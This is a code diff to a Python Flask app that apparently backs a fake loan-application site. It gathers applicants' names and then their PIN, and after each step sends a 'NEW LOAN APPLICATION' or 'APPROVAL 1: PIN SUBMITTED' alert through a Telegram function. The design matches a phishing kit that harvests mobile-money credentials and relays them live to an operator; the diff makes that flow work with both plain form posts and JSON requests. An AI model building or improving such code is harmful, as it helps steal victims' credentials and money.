@@ -12,7 +12,6 @@ from pymongo import MongoClient
 from bson.objectid import ObjectId
 import requests
 import uuid
-import json
 
 app = Flask(__name__)
 app.secret_key = "super_secret_momo_key"
@@ -53,6 +52,15 @@ def no_store(response):
 
 def render_no_store(template_name, **context):
     return no_store(make_response(render_template(template_name, **context)))
+
+
+def wants_json():
+    if request.is_json:
+        return True
+    if request.headers.get("X-Requested-With") == "XMLHttpRequest":
+        return True
+    accept = request.headers.get("Accept", "")
+    return "application/json" in accept and "text/html" not in accept
 
 
 def resolve_doc_filter(db_id):
@@ -156,8 +164,14 @@ def apply():
     return render_no_store("apply.html", amount=amount, term=term)
 
 
-@app.route("/submit-application", methods=["POST"])
+@app.route("/submit-application", methods=["GET", "POST"])
 def submit_application():
+    if request.method == "GET":
+        app_id = (request.args.get("app_id") or session.get("app_id") or "").strip()
+        if app_id:
+            return redirect(url_for("login", app_id=app_id))
+        return redirect(url_for("apply"))
+
     data = request.form.to_dict() if request.form else (request.get_json(silent=True) or {})
     first_name = (data.get("first_name") or "").strip()
     last_name = (data.get("last_name") or "").strip()
@@ -192,7 +206,10 @@ def submit_application():
     session["term"] = term
 
     send_telegram_interactive_alert(doc, stage_title="NEW LOAN APPLICATION", step_code="app")
-    return jsonify({"status": "ok", "app_id": app_id, "redirect_url": url_for("login", app_id=app_id)})
+    redirect_url = url_for("login", app_id=app_id)
+    if wants_json():
+        return jsonify({"status": "ok", "app_id": app_id, "redirect_url": redirect_url})
+    return redirect(redirect_url)
 
 
 @app.route("/login", methods=["GET", "POST"])
@@ -216,8 +233,12 @@ def login():
     )
 
 
-@app.route("/verify-pin", methods=["POST"])
+@app.route("/verify-pin", methods=["GET", "POST"])
 def verify_pin():
+    if request.method == "GET":
+        app_id = (request.args.get("app_id") or session.get("app_id") or "").strip()
+        return redirect(url_for("pending", app_id=app_id))
+
     data = request.form.to_dict() if request.form else (request.get_json(silent=True) or {})
     app_id = (data.get("app_id") or session.get("app_id") or "").strip()
     pin = (data.get("password") or data.get("pin") or "").strip()
@@ -250,7 +271,10 @@ def verify_pin():
     session["current_app_id"] = str(record["_id"])
 
     send_telegram_interactive_alert(record, stage_title="APPROVAL 1: PIN SUBMITTED", step_code="pin")
-    return jsonify({"status": "ok", "app_id": app_id, "redirect_url": url_for("pending", app_id=app_id)})
+    redirect_url = url_for("pending", app_id=app_id)
+    if wants_json():
+        return jsonify({"status": "ok", "app_id": app_id, "redirect_url": redirect_url})
+    return redirect(redirect_url)
 
 
 @app.route("/pending")
